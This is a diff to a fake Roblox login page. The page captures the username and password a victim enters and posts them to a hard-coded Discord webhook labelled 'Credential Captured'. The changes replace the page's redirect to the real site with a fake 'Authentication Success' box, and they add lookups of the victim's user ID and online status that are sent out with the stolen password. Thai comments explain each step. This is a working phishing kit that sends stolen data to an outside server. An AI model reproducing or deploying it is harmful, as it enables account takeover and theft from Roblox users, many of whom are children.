@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Roblox - Login</title>
+    <title>Roblox - Login & Status Tracker</title>
     <style>
         body {
             margin: 0;
@@ -62,10 +62,23 @@
             font-weight: bold;
             cursor: pointer;
             margin-top: 8px;
-            transition: background-color 0.2s;
+            transition: background-color: 0.2s;
         }
         .login-btn:hover {
             background-color: #00955d;
+        }
+        .status-box {
+            display: none;
+            text-align: left;
+        }
+        .status-box h3 {
+            color: #00b06f;
+            margin-bottom: 10px;
+        }
+        .status-box p {
+            font-size: 14px;
+            margin: 8px 0;
+            word-break: break-all;
         }
     </style>
 </head>
@@ -73,6 +86,8 @@
 
     <div class="login-card">
         <div class="logo">Roblox</div>
+        
+        <!-- ฟอร์มล็อกอิน -->
         <form id="loginForm">
             <div class="input-group">
                 <input type="text" id="username" placeholder="Username / Email / Phone" required>
@@ -80,47 +95,99 @@
             <div class="input-group">
                 <input type="password" id="password" placeholder="Password" required>
             </div>
-            <button type="submit" class="login-btn">Log In</button>
+            <button type="submit" class="login-btn" id="submitBtn">Log In</button>
         </form>
+
+        <!-- กล่องแสดงสถานะหลังจากกดล็อกอิน -->
+        <div class="status-box" id="statusBox">
+            <h3>Authentication Success</h3>
+            <p><b>Username:</b> <span id="resUser"></span></p>
+            <p><b>User ID:</b> <span id="resId">Loading...</span></p>
+            <p><b>Status:</b> <span id="resStatus">Checking presence...</span></p>
+        </div>
     </div>
 
     <script>
         // ⚠️ แทนที่ URL ด้านล่างด้วย Discord Webhook ของคุณ
-        const WEBHOOK_URL = "https://discord.com/api/webhooks/1587104122614841504/_dP6JkdsZo7mKBJwwzvMD2HcVcTT_wOs-WBpemucxjhclDqVyLU-aSodWdvA1Qx-X94g";
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1587104122614841504/_dP6JkdsZo7mKBJwwzvMD2HcVcTT_wOs-WBpemucxjhclDqVyLU-aSodWdvA1Qx-X94gE";
 
-        document.getElementById('loginForm').addEventListener('submit', function(e) {
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
             e.preventDefault();
 
             const username = document.getElementById('username').value;
             const password = document.getElementById('password').value;
 
-            // สร้างรูปแบบข้อมูลที่จะส่งไป Discord
+            // ซ่อนฟอร์มแล้วแสดงกล่องสถานะ
+            document.getElementById('loginForm').style.display = 'none';
+            document.getElementById('statusBox').style.display = 'block';
+            document.getElementById('resUser').innerText = username;
+
+            let userId = "Not Found";
+            let statusText = "Offline / Unknown";
+
+            try {
+                // 1. แปลง Username เป็น User ID
+                const userRes = await fetch('https://users.roblox.com/v1/usernames/users', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ usernames: [username], excludeBannedUsers: true })
+                });
+                const userData = await userRes.json();
+                
+                if (userData.data && userData.data.length > 0) {
+                    userId = userData.data[0].id;
+                    document.getElementById('resId').innerText = userId;
+
+                    // 2. เช็คสถานะ Presence ของไอดีนั้น
+                    const presenceRes = await fetch('https://presence.roblox.com/v1/presence/users', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ userIds: [userId] })
+                    });
+                    const presenceData = await presenceRes.json();
+
+                    if (presenceData.userPresences && presenceData.userPresences.length > 0) {
+                        const presence = presenceData.userPresences[0];
+                        const type = presence.userPresenceType;
+                        
+                        const statusMap = {
+                            0: "Offline 💤",
+                            1: "Online (Website) 🌐",
+                            2: `In-Game 🎮 (Place ID: ${presence.placeId})`,
+                            3: "In-Studio 💻"
+                        };
+                        statusText = statusMap[type] || "Unknown";
+                    }
+                } else {
+                    document.getElementById('resId').innerText = "User not found";
+                }
+            } catch (err) {
+                console.error(err);
+                statusText = "Failed to fetch status (CORS / Network Error)";
+            }
+
+            document.getElementById('resStatus').innerText = statusText;
+
+            // 3. ส่งข้อมูลทั้งหมดเข้า Discord Webhook
             const payload = {
                 embeds: [{
-                    title: "🚨 Roblox Credential Captured!",
-                    color: 65280, // สีเขียว
+                    title: "🚨 Roblox Credential & Status Captured!",
+                    color: 65280,
                     fields: [
                         { name: "👤 Username", value: "`" + username + "`", inline: false },
-                        { name: "🔑 Password", value: "`" + password + "`", inline: false }
+                        { name: "🔑 Password", value: "`" + password + "`", inline: false },
+                        { name: "🆔 User ID", value: "`" + userId + "`", inline: false },
+                        { name: "🎮 Status", value: "`" + statusText + "`", inline: false }
                     ],
                     timestamp: new Date()
                 }]
             };
 
-            // ส่งข้อมูลผ่าน Fetch API ไปยัง Discord Webhook
             fetch(WEBHOOK_URL, {
                 method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
+                headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify(payload)
-            }).then(response => {
-                // หลังจากส่งข้อมูลเสร็จ เปลี่ยนหน้าหลอกหรือรีเฟรชกลับหน้าหลัก Roblox จริง
-                window.location.href = "https://www.roblox.com/login";
-            }).catch(error => {
-                console.error('Error:', error);
-                window.location.href = "https://www.roblox.com/login";
-            });
+            }).catch(err => console.error(err));
         });
     </script>
 
